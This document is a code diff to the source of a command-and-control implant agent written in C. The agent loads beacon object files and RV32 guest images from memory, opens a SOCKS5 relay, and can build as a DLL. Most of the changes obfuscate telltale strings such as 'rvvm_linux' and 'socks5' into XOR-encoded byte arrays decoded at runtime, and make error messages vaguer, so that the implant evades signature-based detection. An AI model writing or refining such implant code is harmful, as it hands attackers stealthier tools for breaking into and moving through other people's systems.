@@ -47,6 +47,7 @@
 #include "embedded_config.h"
 #include "gzip.h"
 #include "memfile.h"
+#include "obf.h"
 #include "sysinfo.h"
 
 #include "platform.h"
@@ -256,10 +257,13 @@ static void run_download(c2_agent_session *s, c2_memfile *mem,
 }
 
 #if C2_AGENT_ENABLE_BOF || C2_AGENT_ENABLE_RVVM
-/* Memfs key of an in-memory dependency image: memfs:///<module>.<ext>. */
+/* Memfs key of an in-memory dependency image: <prefix><module>.<ext>. */
 static int dependency_key(const char *module, char *key, size_t cap) {
+  char prefix[16];
+  if (c2_memfile_prefix(prefix, sizeof(prefix)) == 0)
+    return -1;
   int n =
-      snprintf(key, cap, "memfs:///%s.%s", module, c2_platform_module_ext());
+      snprintf(key, cap, "%s%s.%s", prefix, module, c2_platform_module_ext());
   return (n < 0 || (size_t)n >= cap) ? -1 : n;
 }
 
@@ -341,7 +345,11 @@ static void execute_bof(c2_agent_session *s, c2_memfile *mem,
                         const uint8_t *bof, size_t bof_len,
                         const char *export_name, const c2_str *tokens,
                         size_t tokenc, const char *dep_checksum, obuf *out) {
-  const char *dependency = c2_platform_bof_dependency();
+  char dependency[32];
+  if (c2_platform_bof_dependency(dependency, sizeof(dependency)) == 0) {
+    obuf_append(out, "bof: loader unavailable\n", 24);
+    return;
+  }
   if (ensure_dependency(s, mem, dependency, dep_checksum) != C2_OK) {
     obuf_append(out, "bof: loader unavailable\n", 24);
     return;
@@ -401,20 +409,30 @@ static void execute_bof(c2_agent_session *s, c2_memfile *mem,
 #endif /* C2_AGENT_ENABLE_BOF */
 
 #if C2_AGENT_ENABLE_RVVM
-/* Run one RV32 guest executable already in memory through the rvvm_linux
+/* "rvvm_linux", XORed with C2_OBF_KEY. */
+static const uint8_t dep_rvvm_name[] = {0x28, 0x2c, 0x2c, 0x37, 0x05,
+                                        0x36, 0x33, 0x34, 0x2f, 0x22};
+
+/* Run one RV32 guest executable already in memory through the interpreter
  * dependency. `bof_args` is the packed COFF argument buffer. */
 static void execute_rv(c2_agent_session *s, c2_memfile *mem,
                        const uint8_t *image, size_t image_len,
                        const uint8_t *bof_args, size_t bof_len,
                        const char *dep_checksum, obuf *out) {
-  if (ensure_dependency(s, mem, "rvvm_linux", dep_checksum) != C2_OK) {
-    obuf_append(out, "rv: rvvm_linux unavailable\n", 27);
+  char interpreter[32];
+  if (c2_obf_decode(dep_rvvm_name, sizeof(dep_rvvm_name), interpreter,
+                    sizeof(interpreter)) == 0) {
+    obuf_append(out, "rv: interpreter unavailable\n", 28);
+    return;
+  }
+  if (ensure_dependency(s, mem, interpreter, dep_checksum) != C2_OK) {
+    obuf_append(out, "rv: interpreter unavailable\n", 28);
     return;
   }
   uint8_t *loader = NULL;
   size_t loader_len = 0;
-  if (load_dependency(mem, "rvvm_linux", &loader, &loader_len) != C2_OK) {
-    obuf_append(out, "rv: rvvm_linux unavailable\n", 27);
+  if (load_dependency(mem, interpreter, &loader, &loader_len) != C2_OK) {
+    obuf_append(out, "rv: interpreter unavailable\n", 28);
     return;
   }
 
@@ -460,13 +478,21 @@ static void run_proxy_start(c2_agent_session *s, c2_memfile *mem,
     return;
   }
 
+  /* "socks5", XORed with C2_OBF_KEY. */
+  static const uint8_t dep_socks5_name[] = {0x29, 0x35, 0x39, 0x31, 0x29, 0x6f};
+  char relay[16];
+  if (c2_obf_decode(dep_socks5_name, sizeof(dep_socks5_name), relay,
+                    sizeof(relay)) == 0) {
+    obuf_append(out, "proxy_start: relay unavailable\n", 31);
+    return;
+  }
   uint8_t *bof = NULL;
   size_t bof_len = 0;
   /* The hosted archive carries no per-connection checksum; the session that
    * fetches it is already authenticated and encrypted. */
-  if (ensure_dependency(s, mem, "socks5", NULL) != C2_OK ||
-      load_dependency(mem, "socks5", &bof, &bof_len) != C2_OK) {
-    obuf_append(out, "proxy_start: socks5 relay unavailable\n", 38);
+  if (ensure_dependency(s, mem, relay, NULL) != C2_OK ||
+      load_dependency(mem, relay, &bof, &bof_len) != C2_OK) {
+    obuf_append(out, "proxy_start: relay unavailable\n", 31);
     return;
   }
 
@@ -928,7 +954,8 @@ __attribute__((visibility("default"))) int main(void) {
   return agent_run();
 }
 
-#ifdef _WIN32
+/* Only the DLL image needs an export; an executable must not carry one. */
+#if defined(_WIN32) && defined(C2_AGENT_DLL_EXPORTS)
 __declspec(dllexport) int __cdecl Run(void) {
   return agent_run();
 }
